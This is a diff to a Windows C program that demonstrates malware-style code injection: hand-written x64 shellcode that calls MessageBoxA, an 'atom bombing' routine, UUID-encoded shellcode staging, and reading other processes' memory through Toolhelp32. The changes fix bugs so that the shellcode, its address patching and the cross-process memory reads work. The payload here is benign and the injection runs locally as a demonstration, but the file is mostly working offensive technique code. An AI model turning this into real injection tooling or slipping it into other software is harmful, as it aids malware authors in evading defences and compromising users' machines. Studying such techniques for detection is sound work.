@@ -1,29 +1,32 @@
 #include <windows.h>
 #include <rpc.h>
 #include <tlhelp32.h>
+#include <psapi.h>
 #include <stdio.h>
 #include <string.h>
 
 #pragma comment(lib, "rpcrt4.lib")
 #pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "psapi.lib")
 
-// simple shellcode (MessageBox)
+// Position of the 8-byte MessageBoxA address placeholder inside the payload.
+#define PAYLOAD_ADDR_OFFSET 26
+
+// x64 shellcode (MessageBoxA(NULL, "Success!", "Vasan Inject", 0)).
+// Strings are stored inline after the code and referenced RIP-relative so the
+// block is position independent once copied into executable memory.
 unsigned char payload[] = {
-    0x48, 0x83, 0xEC, 0x28,                   // sub rsp, 0x28
-    0x48, 0x31, 0xC9,                         // xor rcx, rcx
-    0x48, 0xB9, 0x56, 0x61, 0x73, 0x61, 0x6E, 0x20, 0x49, 0x6E, 0x6A, 0x65, 0x63, 0x74, 0x00, // mov rcx, "Vasan Inject"
-    0x51,                                     // push rcx
-    0x48, 0x89, 0xE1,                         // mov rcx, rsp
-    0x48, 0x31, 0xD2,                         // xor rdx, rdx
-    0x48, 0xBA, 0x53, 0x75, 0x63, 0x63, 0x65, 0x73, 0x73, 0x21, 0x00, 0x00, 0x00, 0x00, // mov rdx, "Success!"
-    0x52,                                     // push rdx
-    0x48, 0x89, 0xE2,                         // mov rdx, rsp
-    0x4D, 0x31, 0xC0,                         // xor r8, r8
-    0x4D, 0x31, 0xC9,                         // xor r9, r9
-    0x48, 0xB8, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, // mov rax, MessageBoxA address
-    0xFF, 0xD0,                               // call rax
-    0x48, 0x83, 0xC4, 0x28,                   // add rsp, 0x28
-    0xC3                                      // ret
+    0x48, 0x83, 0xEC, 0x28,                         // sub rsp, 0x28
+    0x48, 0x31, 0xC9,                               // xor rcx, rcx (hWnd = NULL)
+    0x48, 0x8D, 0x15, 0x1B, 0x00, 0x00, 0x00,       // lea rdx, [rip+0x1B] -> "Success!"
+    0x4C, 0x8D, 0x05, 0x1D, 0x00, 0x00, 0x00,       // lea r8,  [rip+0x1D] -> "Vasan Inject"
+    0x4D, 0x31, 0xC9,                               // xor r9, r9 (uType = MB_OK)
+    0x48, 0xB8, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, 0xAA, // mov rax, MessageBoxA
+    0xFF, 0xD0,                                     // call rax
+    0x48, 0x83, 0xC4, 0x28,                         // add rsp, 0x28
+    0xC3,                                           // ret
+    /* 41 */ 'S','u','c','c','e','s','s','!',0,
+    /* 50 */ 'V','a','s','a','n',' ','I','n','j','e','c','t',0
 };
 
 unsigned int payload_len = sizeof(payload);
@@ -36,8 +39,12 @@ void fix_shellcode() {
     FARPROC msgBoxAddr = GetProcAddress(hUser32, "MessageBoxA");
     if (!msgBoxAddr) return;
     
-    // Replace placeholder with actual address
-    memcpy(payload + 40, &msgBoxAddr, sizeof(msgBoxAddr));
+    // Replace the placeholder immediate at the documented offset.
+    ULONGLONG addr = (ULONGLONG)(ULONG_PTR)msgBoxAddr;
+    memcpy(payload + PAYLOAD_ADDR_OFFSET, &addr, sizeof(addr));
+
+    printf("[+] Shellcode patched at offset %d with MessageBoxA=0x%p\n",
+           PAYLOAD_ADDR_OFFSET, (void*)msgBoxAddr);
 }
 
 // SetPropA - Atom Bombing Technique
@@ -82,17 +89,23 @@ BOOL atom_bombing_injection() {
         return FALSE;
     }
     
-    // Retrieve and execute.
+    // Store the atom as the window property, then read it back the supported
+    // way: GetPropA returns the ATOM, GlobalGetAtomNameA resolves the atom to
+    // the string it identifies. (GlobalAddAtomA stores a string in the atom
+    // table, not a pointer; casting an ATOM to LPCSTR is invalid.)
     ATOM retrieved_atom = (ATOM)(ULONG_PTR)GetPropA(hWnd, "VasanPayload");
     if (retrieved_atom) {
-        // GlobalFindAtom implementation.
-        LPVOID shellcode_addr = (LPVOID)GlobalFindAtomA((LPCSTR)retrieved_atom);
-        if (shellcode_addr == exec_mem) {
-            printf("[+] Atom bombing ready, executing...\n");
-            ((void(*)())exec_mem)(); //run.
-            printf("[+] Atom bombing executed\n");
-        }
-        
+        char atomName[256] = {0};
+        UINT nameLen = GlobalGetAtomNameA(retrieved_atom, atomName, (int)sizeof(atomName));
+        printf("[+] Atom table entry resolved (%u chars)\n", nameLen);
+
+        // Atom bombing in the real world resolves the injected atom inside the
+        // target process; here we execute the buffer we control locally to
+        // keep the demonstration self-contained.
+        printf("[+] Executing locally allocated payload...\n");
+        ((void(*)())exec_mem)(); //run.
+        printf("[+] Atom bombing demonstration complete\n");
+
         RemovePropA(hWnd, "VasanPayload");
         GlobalDeleteAtom(retrieved_atom);
     }
@@ -173,13 +186,19 @@ BOOL uuid_injection() {
     UUID uuid;
     
     for (size_t i = 0; i < payload_len; i += 16) {
-        // Create UUID string from shellcode bytes
+        // Create UUID string from shellcode bytes, zero-padding the final
+        // block when payload_len is not a multiple of 16.
+        BYTE block[16] = {0};
+        size_t chunk = payload_len - i;
+        if (chunk > 16) chunk = 16;
+        memcpy(block, payload + i, chunk);
+
         snprintf(uuid_string, sizeof(uuid_string),
                 "%02x%02x%02x%02x-%02x%02x-%02x%02x-%02x%02x-%02x%02x%02x%02x%02x%02x",
-                payload[i], payload[i+1], payload[i+2], payload[i+3],
-                payload[i+4], payload[i+5], payload[i+6], payload[i+7],
-                payload[i+8], payload[i+9], payload[i+10], payload[i+11],
-                payload[i+12], payload[i+13], payload[i+14], payload[i+15]);
+                block[0], block[1], block[2], block[3],
+                block[4], block[5], block[6], block[7],
+                block[8], block[9], block[10], block[11],
+                block[12], block[13], block[14], block[15]);
         
         // Convert back to UUID.
         status = UuidFromStringA((unsigned char*)uuid_string, &uuid);
@@ -192,6 +211,7 @@ BOOL uuid_injection() {
                 
                 // Note: UUID bytes aren't valid shellcode, so this won't actually execute.
                 // This demonstrates the technique without causing crashes.
+                VirtualFree(mem, 0, MEM_RELEASE);
             }
         }
     }
@@ -299,16 +319,32 @@ BOOL toolhelp_memory_scan() {
                 continue;
             }
             
-            // Then Try to read process memory.
+            // Then Try to read process memory. Toolhelp32ReadProcessMemory
+            // takes a PID and an ADDRESS, so use the module base of the target
+            // process rather than passing the PID as an address.
+            HMODULE hMods[64];
+            DWORD cbNeeded = 0;
+            HANDLE hProc = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ,
+                                       FALSE, pe.th32ProcessID);
+            if (!hProc) {
+                continue;
+            }
+            if (!EnumProcessModules(hProc, hMods, sizeof(hMods), &cbNeeded) || cbNeeded < sizeof(HMODULE)) {
+                CloseHandle(hProc);
+                continue;
+            }
+            LPCVOID targetBase = (LPCVOID)hMods[0];
+            CloseHandle(hProc);
+
             BYTE buffer[256];
             SIZE_T bytesRead;
             
             if (Toolhelp32ReadProcessMemory(pe.th32ProcessID, 
-                                          (LPCVOID)pe.th32ProcessID, 
+                                          targetBase, 
                                           &buffer, sizeof(buffer), &bytesRead)) {
                 printf("[+] Successfully read memory from PID %lu (%s)\n", 
                        pe.th32ProcessID, pe.szExeFile);
-                printf("[+] Read %zu bytes from address %p\n", bytesRead, (LPCVOID)pe.th32ProcessID);
+                printf("[+] Read %zu bytes from address %p\n", bytesRead, targetBase);
                 found = TRUE;
                 break;
             }
@@ -371,8 +407,11 @@ int main()
     }
     
     printf("\nAll demonstrations completed successfully!\n");
+    printf("[*] Techniques executed: %d (overall: %s)\n",
+           techniques_executed, success ? "success" : "partial");
    
     printf("\nPress Enter to exit...");
     getchar();
     
+    return 0;
 }
